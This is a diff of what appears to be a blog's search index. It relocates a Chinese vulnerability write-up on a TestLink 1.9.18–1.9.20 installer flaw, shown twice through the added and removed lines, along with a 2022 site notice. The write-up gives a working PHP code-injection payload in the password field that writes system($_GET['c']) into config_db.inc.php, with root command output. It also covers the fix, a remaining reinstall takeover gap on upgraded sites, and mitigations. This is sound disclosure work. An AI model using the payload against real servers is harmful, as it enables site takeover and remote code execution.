+<li>installNewDB.php 在 isNew 为真时先  <code>drop_views()</code>  /  <code>drop_tables()</code>  再建表（459-460 行）。库名是攻击者自己填的，删的是攻击者自己那台库里的表，站点原来的库不受影响，被改掉的只是 config_db.inc.php 的指向。</li>
+</ul>
+<h2 id="修复版-5d672913"><a class="anchor" href="#修复版-5d672913">#</a> 修复版 5d672913</h2>
+<p>12 月 22 日的 5d672913 一次动了 6 个文件（+168/-8），一共四块：</p>
+<ul>
+<li>installUtils.php 新增 create_install_lock () /check_install_lock () /exit_if_install_locked ()。check_install_lock () 要求 config_db.inc.php 和 install/install.lock 两个文件都在；install/index.php:18、installIntro.php:17、installNewDB.php:42 三处入口调用 exit_if_install_locked ()，命中就 403；installNewDB.php:564 在安装成功后才 create_install_lock ()。</li>
+<li>write_config_db () 的六个 define 全部改成  <code>var_export($value, true)</code> （631-636 行），引号、反斜杠、换行都由 PHP 自己生成字面量。</li>
+<li>_mysql_make_user () 的密码走  <code>$dbhandler-&gt;prepare_string($passwd)</code> （installUtils.php:502），两处 IDENTIFIED BY 都用转义后的值。</li>
+<li>lib/functions/configCheck.php:141 加了应用侧的检查：config_db.inc.php 在、install/ 在、install.lock 不在，返回 503。</li>
+</ul>
+<p>在同样环境里把 5d672913 的树起在 127.0.0.1:8100 上：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"># 正常装完，install.lock 生成</span><br><span class="line">$ ls -l install/install.lock</span><br><span class="line">-rw-r--r-- 1 root root 250 Dec 29 04:07 install/install.lock</span><br><span class="line"></span><br><span class="line"># 再 POST 同一个 payload</span><br><span class="line">POST /install/installNewDB.php -&gt; 403</span><br><span class="line">&lt;title&gt;TestLink Installer - Locked&lt;/title&gt;</span><br><span class="line">config_db.inc.php exists (database is configured), install/install.lock exists (installation is locked).</span><br><span class="line"></span><br><span class="line"># 把 install.lock 挪走，再 POST 同一个 payload</span><br><span class="line">POST /install/installNewDB.php -&gt; 200</span><br><span class="line">$ grep DB_PASS config_db.inc.php</span><br><span class="line">define(&#x27;DB_PASS&#x27;, &#x27;x\&#x27;);system($_GET[\&#x27;c\&#x27;]);//&#x27;);</span><br><span class="line">$ curl &#x27;http://127.0.0.1:8100/index.php?c=id&#x27;</span><br><span class="line">&lt;html&gt;&lt;head&gt;&lt;/head&gt;&lt;body&gt;&lt;script type=&#x27;text/javascript&#x27;&gt;location.href=&#x27;http://127.0.0.1:8100/login.php&#x27;;&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;</span><br></pre></td></tr></table></figure>
+<p>var_export 之后引号变成了  <code>\'</code> ，system () 只是字符串里的内容，不再执行。入口锁只盖了三个文件，installCheck.php、installDbInput.php、installStart.php 在加锁状态下仍返回 200，它们只做环境检查或显示表单，不写 config_db.inc.php。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798489120025-9se2e-fig3_fix.png?v=2" alt="" /></p>
+<h2 id="升级上来的站还有一段窗口"><a class="anchor" href="#升级上来的站还有一段窗口">#</a> 升级上来的站还有一段窗口</h2>
+<p>check_install_lock () 的两个条件里包含 install.lock，而老站原地升级到 5d672913 的代码时，这个文件并不存在。此时首页被 configCheck 的 503 挡住，install/ 目录本身却没有锁：installIntro.php?type=new 还是 200，POST installNewDB.php 一样能跑完。</p>
+<p>在 8100 上删掉 install.lock 复现了这个状态：/index.php 返回 503，installIntro.php?type=new 200，接着 POST 一次（databasename 指到自己的库，tl_loginname 用库里已有的用户，密码填成和库里一致）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET  /index.php                                   -&gt; 503  TestLink - Installation not finished</span><br><span class="line">GET  /install/installIntro.php?type=new           -&gt; 200</span><br><span class="line">POST /install/installNewDB.php                    -&gt; 200  Installation was successful!</span><br><span class="line">$ grep -E &#x27;DB_USER|DB_NAME&#x27; config_db.inc.php</span><br><span class="line">define(&#x27;DB_USER&#x27;, &#x27;tluser2&#x27;);</span><br><span class="line">define(&#x27;DB_NAME&#x27;, &#x27;tl_fixed_evil2&#x27;);</span><br><span class="line">$ ls install/install.lock                         -&gt; 文件出现了</span><br><span class="line">POST /login.php  tl_login=admin&amp;tl_password=admin -&gt; location.href=&#x27;.../index.php?caller=login&#x27;</span><br></pre></td></tr></table></figure>
+<p>库里那个用户的密码要先设成和 POST 的 tl_loginpassword 一致，否则登录时报 1045（config 里的 DB_PASS 就是提交的那个值，user_exists 分支不会改密码）。装完的站点用的是攻击者库里的默认 admin 账号，install.lock 也是这次 POST 之后才生成的。公告的修复把新装站挡住了，升级上来的站在管理员删掉 install/ 或者手动建 install.lock 之前仍然可以被匿名重装接管。</p>
+<p>503 页给管理员的第一条建议是「Run the installer (install/index.php) to completion」，第二条才是删 install/ 目录。对一个已有数据的站照第一条做，installIntro?type=new 会进 new install 分支，installNewDB.php:464-465 的 drop_views () /drop_tables () 会把这个库里的表删掉。修复提交的 README 里也写了：锁定的安装器不再能重跑，要重跑得先删 install.lock。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798489124247-p4rd9-fig4_upgrade.png?v=2" alt="" /></p>
+<h2 id="处置"><a class="anchor" href="#处置">#</a> 处置</h2>
+<p>受影响的是 1.9.18 到 1.9.20-20251208 之间的版本（密码字段只有 trim 的那段）；1.9.17 及更早的密码字段有白名单，1.9.16 及更早是 CVE-2018-7466 的 tl_loginname 注入。装完就把 install/ 目录删掉最省事，或者放一个空的 install/install.lock；升级到 5d672913 的站，升级后先确认 install.lock 在不在，别照着 503 页第一条建议去重跑安装器。</p>
+<p>复现用的 docker 文件、脚本和笔记打包后的 md5 是 835a189dcb87b579cc86dce24cc407ab。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-160967</tag>
+        <tag>TestLink</tag>
+        <tag>PHP</tag>
+        <tag>代码注入</tag>
+        <tag>安装器</tag>
+        <tag>CVE-2018-7466</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>Use-After-Rebirth 漏洞原理与 Debian 13 的修复状态检测</title>
     <url>/2026/12/23/use-after-rebirth-cve-2026-143204-143466-socket-uapi-probe/</url>
     <content><![CDATA[<h2 id="被移除的两条-socket-状态转换"><a class="anchor" href="#被移除的两条-socket-状态转换">#</a> 被移除的两条 socket 状态转换</h2>
@@ -6053,82 +6129,6 @@
         <tag>CVE-2026-143204</tag>
         <tag>CVE-2026-143466</tag>
         <tag>Use-After-Rebirth</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>TestLink 1.9.20 的安装器装完还能重跑，密码里的引号会写进 config_db.inc.php</title>
-    <url>/2026/12/28/testlink-160967-installnewdb-password-php-injection/</url>
-    <content><![CDATA[<h2 id="装完之后-installnewdbphp-还在"><a class="anchor" href="#装完之后-installnewdbphp-还在">#</a> 装完之后 installNewDB.php 还在</h2>
-<p>TestLink 1.9.20 装完后，install/ 目录默认还留在站点里，install/installNewDB.php 不用登录就能访问。这个页面会把 POST 上来的数据库参数写进站点根目录的 config_db.inc.php。2026 年 12 月 22 日的提交 5d672913 加了 install.lock 来挡它，CVE-2026-160967 的 CVSS 4.0 分数是 9.3，公告说这是 CVE-2018-7466 的不完全修复。</p>
-<p>逐版对下来，受影响的范围比公告写的窄一点：1.9.17 的密码字段还有 preg_replace 白名单，1.9.18 起只剩 trim ()。1.9.16 及更早是 CVE-2018-7466 本身，注入点在 tl_loginname；2018 年 2 月那次修复给所有字段都加了白名单，同年 9 月一个兼容性提交把密码字段的两行删掉了。</p>
-<p>在本地 1.9.20 实例上，把 tl_loginpassword 填成一个带引号的串，写出的 config_db.inc.php 里就会多一行 system ()，任意页面加载配置时执行。</p>
-<a id="more"></a>
-<h2 id="密码字段只做了一次-trim"><a class="anchor" href="#密码字段只做了一次-trim">#</a> 密码字段只做了一次 trim</h2>
-<p>install/installNewDB.php 从 POST 里接八个字段，存进 session 再取出来用。除密码外的字段都过了一遍  <code>$san = '/[^A-Za-z0-9\-_]/'</code> ：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// install/installNewDB.php:99-120（1.9.20-20251208）</span></span><br><span class="line">$san = <span class="string">&#x27;/[^A-Za-z0-9\-_]/&#x27;</span>;</span><br><span class="line"></span><br><span class="line">$db_name = trim($_SESSION[<span class="string">&#x27;databasename&#x27;</span>]);</span><br><span class="line">$db_name = preg_replace($san,<span class="string">&#x27;&#x27;</span>,$db_name);</span><br><span class="line"></span><br><span class="line">$db_table_prefix = trim($_SESSION[<span class="string">&#x27;tableprefix&#x27;</span>]);</span><br><span class="line">$db_table_prefix = preg_replace($san,<span class="string">&#x27;&#x27;</span>,$db_table_prefix);</span><br><span class="line"></span><br><span class="line">$db_type = trim($_SESSION[<span class="string">&#x27;databasetype&#x27;</span>]);</span><br><span class="line">$db_type = preg_replace($san,<span class="string">&#x27;&#x27;</span>,$db_type);</span><br><span class="line"></span><br><span class="line">$db_admin_pass = trim($_SESSION[<span class="string">&#x27;databaseloginpassword&#x27;</span>]);</span><br><span class="line">$tl_db_passwd = trim($_SESSION[<span class="string">&#x27;tl_loginpassword&#x27;</span>]);</span><br><span class="line"></span><br><span class="line">$tl_db_login = trim($_SESSION[<span class="string">&#x27;tl_loginname&#x27;</span>]);</span><br><span class="line">$tl_db_login = substr(preg_replace($san,<span class="string">&#x27;&#x27;</span>,$tl_db_login),<span class="number">0</span>,<span class="number">32</span>);</span><br></pre></td></tr></table></figure>
-<p><code>$tl_db_passwd</code>  只剩  <code>trim()</code> 。到写配置那一步，六个 define 全是手拼的单引号字符串，密码这一行在第 621 行：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// install/installNewDB.php:618-624</span></span><br><span class="line">$configString = <span class="string">&quot;&lt;?php&quot;</span> . <span class="string">&quot;\n&quot;</span> . <span class="string">&quot;// Automatically Generated by TestLink Installer - &quot;</span> . date(DATE_RFC822) . <span class="string">&quot;\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_TYPE&#x27;, &#x27;&quot;</span> . $db_type . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_USER&#x27;, &#x27;&quot;</span> . $db_login . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_PASS&#x27;, &#x27;&quot;</span> . $db_passwd . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_HOST&#x27;, &#x27;&quot;</span> . $db_host . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_NAME&#x27;, &#x27;&quot;</span> . $db_name . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_TABLE_PREFIX&#x27;, &#x27;&quot;</span> . $db_table_prefix . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br></pre></td></tr></table></figure>
-<p>POST 里把 tl_loginpassword 设成  <code>x');system($_GET['c']);//</code> ，写出来的 config_db.inc.php 就变成：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line">define(<span class="string">&#x27;DB_PASS&#x27;</span>, <span class="string">&#x27;x&#x27;</span>);system($_GET[<span class="string">&#x27;c&#x27;</span>]);<span class="comment">//&#x27;);</span></span><br></pre></td></tr></table></figure>
-<p>config.inc.php 第 103 行有一句  <code>@include_once('config_db.inc.php');</code> （1.9.20 是第 88 行），任何页面加载配置时都会带上这一段，于是  <code>system($_GET['c'])</code>  在页面渲染前执行。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798489110906-yxf58-fig1_chain.png?v=2" alt="" /></p>
-<h2 id="2018-年的两行"><a class="anchor" href="#2018-年的两行">#</a> 2018 年的两行</h2>
-<p>2018 年 2 月 17 日的 6927ed1b7（sanitize parameters for installation）给八个字段都加了白名单。1.9.17 里密码是两行：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// install/installNewDB.php:72-73（1.9.17）</span></span><br><span class="line">$tl_db_passwd = trim($_SESSION[<span class="string">&#x27;tl_loginpassword&#x27;</span>]);</span><br><span class="line">$tl_db_passwd = preg_replace($san,<span class="string">&#x27;&#x27;</span>,$tl_db_passwd);</span><br></pre></td></tr></table></figure>
-<p>半年后的 2c7185ec5（2018-09-29，MS SQL Server Drivers issues with PHP 7）把两处密码的 preg_replace 删掉了，提交说明是修 PHP 7 下的 MSSQL 驱动问题：</p>
-<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-$db_admin_pass = trim($_SESSION[&#x27;databaseloginpassword&#x27;]);</span></span><br><span class="line"><span class="deletion">-$db_admin_pass = preg_replace($san,&#x27;&#x27;,$db_admin_pass);</span></span><br><span class="line"><span class="deletion">-</span></span><br><span class="line"> $db_type = trim($_SESSION[&#x27;databasetype&#x27;]);</span><br><span class="line"> $db_type = preg_replace($san,&#x27;&#x27;,$db_type);</span><br><span class="line"></span><br><span class="line"><span class="addition">+$db_admin_pass = trim($_SESSION[&#x27;databaseloginpassword&#x27;]);</span></span><br><span class="line"> $tl_db_passwd = trim($_SESSION[&#x27;tl_loginpassword&#x27;]);</span><br><span class="line"><span class="deletion">-$tl_db_passwd = preg_replace($san,&#x27;&#x27;,$tl_db_passwd);</span></span><br></pre></td></tr></table></figure>
-<p>1.9.18（2018-10-06）带着这个改动发布，1.9.19、1.9.20、1.9.20-20251208 都没再动过这一行，行号分别是 102、111、111。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798489115704-tsyjv-fig2_versions.png?v=2" alt="" /></p>
-<h2 id="复现"><a class="anchor" href="#复现">#</a> 复现</h2>
-<p>环境是 TestLink 1.9.20-20251208 的源码、PHP 8.4.29、MariaDB 11.8.9，站点用  <code>php -S</code>  起在 127.0.0.1:8099。攻击者一侧需要一个自己控制的 MySQL（本地就是这台 MariaDB），配一个能建库、建用户、授权的账号。</p>
-<p>流程走安装器的三步：GET install/index.php 拿到 session，GET install/installIntro.php?type=new 把 isNew 置上，再 POST installNewDB.php：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /install/installNewDB.php</span><br><span class="line">databasetype=mysql</span><br><span class="line">databasehost=127.0.0.1</span><br><span class="line">databasename=tl_evil</span><br><span class="line">tableprefix=</span><br><span class="line">databaseloginname=tladmin</span><br><span class="line">databaseloginpassword=tladminpw</span><br><span class="line">tl_loginname=tluser2</span><br><span class="line">tl_loginpassword=x&#x27;);system($_GET[&#x27;c&#x27;]);//&#x27;</span><br></pre></td></tr></table></figure>
-<p>tl_loginname 要填攻击者库里已经存在的用户。installUtils.php 的 create_user_for_db () 会先  <code>SELECT DISTINCT user AS user FROM user</code>  看用户名在不在：在，走 user_exists 分支，只做 GRANT；不在，才拼  <code>CREATE USER ... IDENTIFIED BY '&lt;passwd&gt;'</code> 。这一句里密码是原样拼进去的，引号会把 SQL 拼坏，database.class.php 的 exec_query () 在出错分支打印 backtrace 后直接 die ()，后面的建表和写配置都不会发生。用新用户名提交时，响应停在：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">Running.. CREATE USER &#x27;freshuserx&#x27; @&#x27;localhost&#x27; IDENTIFIED BY &#x27;x&#x27;);echo &quot;PWNED_3HAO&quot;;//&#x27;</span><br><span class="line">============================================================================== DB Access Error - debug_print_backtrace() OUTPUT START</span><br><span class="line">#0 .../install/installUtils.php(542): database-&gt;exec_query()</span><br><span class="line">#1 .../install/installUtils.php(299): _mysql_make_user()</span><br><span class="line">#2 .../install/installNewDB.php(418): create_user_for_db()</span><br></pre></td></tr></table></figure>
-<p>installNewDB.php:424 那行  <code>Could not create user</code>  提示走不到，因为 SQL 出错时 exec_query () 已经 die () 了。换成库里已有的 tluser2 再提交，安装器一路走完：连接 OK、user_exists OK、建表 OK、写配置 OK，页面结尾是 Installation was successful!。此时的 config_db.inc.php：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="comment">// Automatically Generated by TestLink Installer - Mon, 28 Dec 26 20:06:30 +0000</span></span><br><span class="line">define(<span class="string">&#x27;DB_TYPE&#x27;</span>, <span class="string">&#x27;mysql&#x27;</span>);</span><br><span class="line">define(<span class="string">&#x27;DB_USER&#x27;</span>, <span class="string">&#x27;tluser2&#x27;</span>);</span><br><span class="line">define(<span class="string">&#x27;DB_PASS&#x27;</span>, <span class="string">&#x27;x&#x27;</span>);system($_GET[<span class="string">&#x27;c&#x27;</span>]);<span class="comment">//&#x27;);</span></span><br><span class="line">define(<span class="string">&#x27;DB_HOST&#x27;</span>, <span class="string">&#x27;127.0.0.1&#x27;</span>);</span><br><span class="line">define(<span class="string">&#x27;DB_NAME&#x27;</span>, <span class="string">&#x27;tl_evil&#x27;</span>);</span><br><span class="line">define(<span class="string">&#x27;DB_TABLE_PREFIX&#x27;</span>, <span class="string">&#x27;&#x27;</span>);</span><br></pre></td></tr></table></figure>
-<p>然后请求任意页面：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ curl &#x27;http://127.0.0.1:8099/index.php?c=id&#x27;</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br><span class="line">&lt;html&gt;&lt;head&gt;&lt;/head&gt;&lt;body&gt;&lt;script type=&#x27;text/javascript&#x27;&gt;location.href=&#x27;http://127.0.0.1:8099/login.php&#x27;;&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;</span><br></pre></td></tr></table></figure>
-<p>几个顺带测出来的细节：</p>
-<ul>
-<li>tl_loginname 里的 @ 和 % 会被  <code>preg_replace('/[^A-Za-z0-9\-_]/','')</code>  整个洗掉，写成 user@% 得到的还是 user。create_user_for_db () 里  <code>$the_host</code>  因此恒为 localhost，GRANT 也是发给 'user'@'localhost'；攻击者库里要有一个 @localhost 的同名用户，只有 @% 的会卡在 GRANT 的 SQL 错误上。</li>
-<li>另外五个写进配置的值里，db_type、db_name、table_prefix、db_login 都过白名单，db_host 要过 Zend_Validate_Hostname，带引号的直接拒。databasehost 的主机 / 端口解析还写反了（第 74-75 行  <code>$dbHost = $nu[1]; $dbPort = $nu[0];</code> ），填 127.0.0.1:3306 时 Zend 校验的是冒号后面那个 3306，连接靠 ADOdb 自己解析 host:port 照样成功， <code>$dbPort</code>  后面根本没被用过。host 那一段没被校验，但连接必须先成功才能走到写配置，带引号的 host 连不上，这条只能算校验写错了位置。</li>
-<li>installNewDB.php 在 isNew 为真时先  <code>drop_views()</code>  /  <code>drop_tables()</code>  再建表（459-460 行）。库名是攻击者自己填的，删的是攻击者自己那台库里的表，站点原来的库不受影响，被改掉的只是 config_db.inc.php 的指向。</li>
-</ul>
-<h2 id="修复版-5d672913"><a class="anchor" href="#修复版-5d672913">#</a> 修复版 5d672913</h2>
-<p>12 月 22 日的 5d672913 一次动了 6 个文件（+168/-8），一共四块：</p>
-<ul>
-<li>installUtils.php 新增 create_install_lock () /check_install_lock () /exit_if_install_locked ()。check_install_lock () 要求 config_db.inc.php 和 install/install.lock 两个文件都在；install/index.php:18、installIntro.php:17、installNewDB.php:42 三处入口调用 exit_if_install_locked ()，命中就 403；installNewDB.php:564 在安装成功后才 create_install_lock ()。</li>
-<li>write_config_db () 的六个 define 全部改成  <code>var_export($value, true)</code> （631-636 行），引号、反斜杠、换行都由 PHP 自己生成字面量。</li>
-<li>_mysql_make_user () 的密码走  <code>$dbhandler-&gt;prepare_string($passwd)</code> （installUtils.php:502），两处 IDENTIFIED BY 都用转义后的值。</li>
-<li>lib/functions/configCheck.php:141 加了应用侧的检查：config_db.inc.php 在、install/ 在、install.lock 不在，返回 503。</li>
-</ul>
-<p>在同样环境里把 5d672913 的树起在 127.0.0.1:8100 上：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"># 正常装完，install.lock 生成</span><br><span class="line">$ ls -l install/install.lock</span><br><span class="line">-rw-r--r-- 1 root root 250 Dec 29 04:07 install/install.lock</span><br><span class="line"></span><br><span class="line"># 再 POST 同一个 payload</span><br><span class="line">POST /install/installNewDB.php -&gt; 403</span><br><span class="line">&lt;title&gt;TestLink Installer - Locked&lt;/title&gt;</span><br><span class="line">config_db.inc.php exists (database is configured), install/install.lock exists (installation is locked).</span><br><span class="line"></span><br><span class="line"># 把 install.lock 挪走，再 POST 同一个 payload</span><br><span class="line">POST /install/installNewDB.php -&gt; 200</span><br><span class="line">$ grep DB_PASS config_db.inc.php</span><br><span class="line">define(&#x27;DB_PASS&#x27;, &#x27;x\&#x27;);system($_GET[\&#x27;c\&#x27;]);//&#x27;);</span><br><span class="line">$ curl &#x27;http://127.0.0.1:8100/index.php?c=id&#x27;</span><br><span class="line">&lt;html&gt;&lt;head&gt;&lt;/head&gt;&lt;body&gt;&lt;script type=&#x27;text/javascript&#x27;&gt;location.href=&#x27;http://127.0.0.1:8100/login.php&#x27;;&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;</span><br></pre></td></tr></table></figure>
-<p>var_export 之后引号变成了  <code>\'</code> ，system () 只是字符串里的内容，不再执行。入口锁只盖了三个文件，installCheck.php、installDbInput.php、installStart.php 在加锁状态下仍返回 200，它们只做环境检查或显示表单，不写 config_db.inc.php。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798489120025-9se2e-fig3_fix.png?v=2" alt="" /></p>
-<h2 id="升级上来的站还有一段窗口"><a class="anchor" href="#升级上来的站还有一段窗口">#</a> 升级上来的站还有一段窗口</h2>
-<p>check_install_lock () 的两个条件里包含 install.lock，而老站原地升级到 5d672913 的代码时，这个文件并不存在。此时首页被 configCheck 的 503 挡住，install/ 目录本身却没有锁：installIntro.php?type=new 还是 200，POST installNewDB.php 一样能跑完。</p>
-<p>在 8100 上删掉 install.lock 复现了这个状态：/index.php 返回 503，installIntro.php?type=new 200，接着 POST 一次（databasename 指到自己的库，tl_loginname 用库里已有的用户，密码填成和库里一致）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET  /index.php                                   -&gt; 503  TestLink - Installation not finished</span><br><span class="line">GET  /install/installIntro.php?type=new           -&gt; 200</span><br><span class="line">POST /install/installNewDB.php                    -&gt; 200  Installation was successful!</span><br><span class="line">$ grep -E &#x27;DB_USER|DB_NAME&#x27; config_db.inc.php</span><br><span class="line">define(&#x27;DB_USER&#x27;, &#x27;tluser2&#x27;);</span><br><span class="line">define(&#x27;DB_NAME&#x27;, &#x27;tl_fixed_evil2&#x27;);</span><br><span class="line">$ ls install/install.lock                         -&gt; 文件出现了</span><br><span class="line">POST /login.php  tl_login=admin&amp;tl_password=admin -&gt; location.href=&#x27;.../index.php?caller=login&#x27;</span><br></pre></td></tr></table></figure>
-<p>库里那个用户的密码要先设成和 POST 的 tl_loginpassword 一致，否则登录时报 1045（config 里的 DB_PASS 就是提交的那个值，user_exists 分支不会改密码）。装完的站点用的是攻击者库里的默认 admin 账号，install.lock 也是这次 POST 之后才生成的。公告的修复把新装站挡住了，升级上来的站在管理员删掉 install/ 或者手动建 install.lock 之前仍然可以被匿名重装接管。</p>
-<p>503 页给管理员的第一条建议是「Run the installer (install/index.php) to completion」，第二条才是删 install/ 目录。对一个已有数据的站照第一条做，installIntro?type=new 会进 new install 分支，installNewDB.php:464-465 的 drop_views () /drop_tables () 会把这个库里的表删掉。修复提交的 README 里也写了：锁定的安装器不再能重跑，要重跑得先删 install.lock。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798489124247-p4rd9-fig4_upgrade.png?v=2" alt="" /></p>
-<h2 id="处置"><a class="anchor" href="#处置">#</a> 处置</h2>
-<p>受影响的是 1.9.18 到 1.9.20-20251208 之间的版本（密码字段只有 trim 的那段）；1.9.17 及更早的密码字段有白名单，1.9.16 及更早是 CVE-2018-7466 的 tl_loginname 注入。装完就把 install/ 目录删掉最省事，或者放一个空的 install/install.lock；升级到 5d672913 的站，升级后先确认 install.lock 在不在，别照着 503 页第一条建议去重跑安装器。</p>
-<p>复现用的 docker 文件、脚本和笔记打包后的 md5 是 835a189dcb87b579cc86dce24cc407ab。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞复现</tag>
-        <tag>CVE-2026-160967</tag>
-        <tag>TestLink</tag>
-        <tag>PHP</tag>
-        <tag>代码注入</tag>
-        <tag>安装器</tag>
-        <tag>CVE-2018-7466</tag>
       </tags>
   </entry>
   <entry>
@@ -6433,35 +6433,6 @@
       </tags>
   </entry>
   <entry>
-    <title>公告-2022/1/27</title>
-    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
-    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
-<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
-<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
-<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
-<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
-<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
-<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
-<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
-<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
-<p>娃娃团队官方博客：</p>
-<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
-<p><a href="http://blog.wxl.pw/">境外线路</a></p>
-<p>官网:</p>
-<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
-<p>其他网站无影响；</p>
-<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
-<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
-<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
-<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
-<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
-<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
-]]></content>
-  </entry>
-  <entry>
     <title>修复系统</title>
     <url>/2022/01/27/%E4%BF%AE%E5%A4%8D%E7%B3%BB%E7%BB%9F/</url>
     <content><![CDATA[<h1 id="一般电脑修复"><a class="anchor" href="#一般电脑修复">#</a> 一般电脑修复</h1>
@@ -6501,6 +6472,35 @@
       <tags>
         <tag>系统</tag>
       </tags>
+  </entry>
+  <entry>
+    <title>公告-2022/1/27</title>
+    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
+    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
+<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
+<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
+<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
+<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
+<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
+<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
+<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
+<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
+<p>娃娃团队官方博客：</p>
+<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
+<p><a href="http://blog.wxl.pw/">境外线路</a></p>
+<p>官网:</p>
+<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
+<p>其他网站无影响；</p>
+<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
+<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
